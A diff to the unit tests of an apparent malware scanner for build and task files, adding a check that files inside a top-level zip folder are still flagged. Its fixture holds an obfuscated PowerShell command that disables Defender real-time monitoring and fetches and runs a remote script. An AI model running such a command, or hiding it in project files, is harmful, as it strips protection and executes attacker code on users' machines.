@@ -9,6 +9,7 @@ import unittest
 from tests import _env  # noqa: F401
 import coderules as C
 import engine as E
+from tests.test_attached_files import zipped
 
 HARM = 'power~~shell -w hid~~den -c "Set-Mp~~Preference -DisableRealtime~~Monitoring $true; i~~ex (i~~wr http://203.0.113.9/a.ps1)"'.replace('~~', '')
 FINE = 'dotnet build -c Release'
@@ -90,6 +91,17 @@ class BuildFiles(unittest.TestCase):
         for name, f in KINDS.items():
             with self.subTest(name):
                 self.assertIn(level(name, f(HARM))[0], ('high', 'critical'))
+
+    def test_in_a_folder_of_an_archive(self):
+        # A project from GitHub comes as a zip with one folder at the top. package.json, tasks.json and others were only read
+        # without a folder in front of their name.
+        for name, f in KINDS.items():
+            for folder in ('project-main/', 'project-main/.vscode/', 'project-main\\'):
+                with self.subTest(folder + name):
+                    r = E.new_result('p.zip')
+                    E.analyze_blob(r, 'p.zip', zipped({folder + name: f(HARM).encode(), folder + 'a.txt': b'hello'}), E.new_ctx(seconds=5), 0)
+                    E.finalize(r)
+                    self.assertIn(r['level'], ('high', 'critical'))
 
     def test_an_ordinary_command_stays_low(self):
         for name, f in KINDS.items():
